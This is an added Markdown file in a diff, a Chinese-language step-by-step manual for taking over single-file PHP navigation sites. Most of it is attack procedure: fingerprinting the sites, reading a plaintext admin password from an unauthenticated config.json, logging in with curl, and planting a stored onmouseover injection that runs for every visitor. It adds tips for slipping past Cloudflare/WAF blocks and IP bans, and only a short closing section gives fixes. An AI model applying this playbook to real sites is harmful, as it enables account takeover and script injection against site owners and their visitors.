@@ -1,0 +1,88 @@
+# 导航站 config.json 未鉴权泄露后台明文口令 + 首页属性注入（复现手册）
+
+## 0. 形态指纹
+- 单文件 PHP 导航站：Web 根同时存在 `config.json`（展示配置）与 `admin.php`（单口令后台）。
+- 常见前置 Cloudflare（响应头 `server: cloudflare`、`cf-ray: ...`）。
+- 后台页面特征：`<title>后台管理 - <site_title></title>`，表单只有
+  `<input type="password" name="password">` + `<button name="login">登录</button>`，无 username、无 CSRF token。
+
+## 1. 匿名读取配置（主判据）
+
+```http
+GET /config.json HTTP/2
+Host: <HOST>
+User-Agent: <浏览器 UA>
+```
+
+实测响应（HTTP/2 200，content-type: application/json，284 字节）：
+
+```json
+{
+    "site_title": "dh",
+    "site_desc": "hi",
+    "links": [
+        {
+            "name": "L",
+            "url": "https://e.com",
+            "icon": "cart",
+            "color": "#fff\" onmouseover=\"document.title='PWN3'"
+        }
+    ],
+    "admin_password": "<REDACTED>"
+}
+```
+
+判据：
+1. HTTP 200 且 `content-type: application/json`；
+2. JSON 顶层出现 `admin_password` 且值为可读明文（非 `$2y$`/32 位 md5）；
+3. `links[]` 与首页外链一一对应 —— 证明这就是渲染首页的那份文件。
+
+## 2. 定位后台入口
+
+```http
+GET /admin.php HTTP/2
+Host: <HOST>
+```
+
+实测：200，8144 字节，`<title>后台管理 - dh</title>`，表单仅一个 password 输入框 + 登录按钮
+（无用户名、无 CSRF token）→ 泄露的 `admin_password` 即该入口全部凭据。
+
+## 3. 口令复用（低频一次）
+
+```bash
+curl -sk -c cj.txt -b cj.txt -X POST https://<HOST>/admin.php \
+  --data-urlencode 'password=<REDACTED>' --data 'login=1' -D -
+```
+
+判据：302 跳后台首页，或 200 且正文出现链接编辑/站点设置表单。
+单口令站点通常没有失败文案差异，**以跳转和后续页面元素为准**，不要靠 body 关键字。
+单次验证即止；连续错误在部分实现里会拉黑来源 IP。
+
+## 4. 属性注入面（链接颜色字段）
+
+后台写入的 `color` 值被原样拼进首页 `<a>` 的 style：
+
+```html
+<a href="https://e.com" ... style="--btn-color: #fff" onmouseover="document.title='PWN3'">
+```
+
+即配置里 `"color": "#fff\" onmouseover=\"document.title='PWN3'"` 中的 `"` 未被转义，
+直接闭合了 `style` 属性，后面的 `onmouseover` 成为元素事件属性 → 属性逃逸 / 存储型 JS 注入，
+对全站访客生效（后台可投放任意脚本、跳转、钓鱼表单）。
+
+复核命令：
+
+```bash
+curl -sk https://<HOST>/ | grep -oE 'style="--btn-color:[^>]*>'
+```
+
+## 5. 失败与误报排除
+- 200 但返回 SPA 外壳/index.html：用随机路径 `/<rand>` 做对照，同样外壳即伪静态回落，不是真文件。
+- 有 `config.json` 但无 `admin_password` 字段：只是展示配置，无法接管。
+- `admin_password` 为哈希：转离线破解，后台硬撞无意义。
+- Cloudflare/WAF 拦非浏览器 UA：改 Chrome UA；必要时解析边缘 IP 用 `--resolve` 直连并保持 `Host`。
+- 本机系统代理导致 502/超时：`curl --noproxy '*'`。
+
+## 6. 影响与收敛建议（给防守方）
+- `config.json` 移到 Web 根之外，口令改存哈希 + 独立鉴权（用户名 + 会话 + CSRF）。
+- `links[].color` 服务端白名单校验 `^#[0-9a-fA-F]{3,8}$`，输出时做 HTML 属性转义。
